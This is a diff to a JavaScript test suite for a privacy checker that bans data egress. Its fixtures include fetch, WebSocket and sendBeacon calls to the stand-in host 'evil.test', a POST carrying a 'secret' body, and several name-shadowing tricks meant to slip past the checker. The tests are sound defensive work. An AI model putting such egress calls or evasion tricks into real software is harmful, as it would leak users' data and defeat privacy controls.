@@ -33,19 +33,20 @@ const FORBIDDEN = [
   ]),
   ["const c = new iframe.contentWindow.WebSocket(url);", "WebSocket is forbidden"],
 ];
+const HOST = 'import { createOcrHost } from "../../api/offscreen/interpreter"; ';
 
 describe("security/privacy.mjs", () => {
   it("enforces no data egress (GET-only omit fetch in the one file that may write it, bans body/POST/WebSocket/sendBeacon)", () => {
     const unauthorizedFetch = parseModule("src/app/api/leak.ts", 'fetch("https://evil.test");');
     const postInFetcher = parseModule(
       FETCHER,
-      'createOcrHost(() => fetch(url, { method: "POST", body: "secret", credentials: "omit" }));',
+      `${HOST}createOcrHost(() => fetch(url, { method: "POST", body: "secret", credentials: "omit" }));`,
     );
     const ws = parseModule("src/app/api/ws.ts", 'new WebSocket("wss://evil.test");');
     const beacon = parseModule("src/app/api/b.ts", 'navigator.sendBeacon("https://evil.test");');
     const safeFetcher = parseModule(
       FETCHER,
-      'createOcrHost({ f: (url) => fetch(url, { mode: "cors", credentials: "omit" }) });',
+      `${HOST}createOcrHost({ f: (url) => fetch(url, { mode: "cors", credentials: "omit" }) });`,
     );
     expect(checkNoDataEgress([unauthorizedFetch]).length).toBe(3);
     expect(checkNoDataEgress([postInFetcher]).length).toBe(3);
@@ -76,7 +77,7 @@ describe("security/privacy.mjs", () => {
 
 /** The code as the argument of the call that narrows a fetch to the asset hosts. */
 function narrowed(code) {
-  return `createOcrHost(() => { ${code} });`;
+  return `${HOST}createOcrHost(() => { ${code} });`;
 }
 
 describe("security/privacy.mjs evasions", () => {
@@ -91,7 +92,15 @@ describe("security/privacy.mjs evasions", () => {
 
   it("rejects a fetch that is not an argument of the call that narrows it to the asset hosts", () => {
     const direct = 'fetch(u, { mode: "cors", credentials: "omit" });';
-    for (const code of [direct, `createOcrHost({}); ${direct}`, `other(() => { ${direct} });`]) {
+    for (const code of [
+      direct,
+      `${HOST}createOcrHost({}); ${direct}`,
+      `${HOST}other(() => { ${direct} });`,
+      `createOcrHost(() => { ${direct} });`,
+      `function createOcrHost(host) { return host; } createOcrHost(() => { ${direct} });`,
+      `import { other as createOcrHost } from "../../api/offscreen/interpreter"; createOcrHost(() => { ${direct} });`,
+      `${HOST}function wire(createOcrHost) { createOcrHost(() => { ${direct} }); }`,
+    ]) {
       expect(run(code, FETCHER), code).toEqual([
         expect.stringContaining("inside the arguments of createOcrHost()"),
       ]);
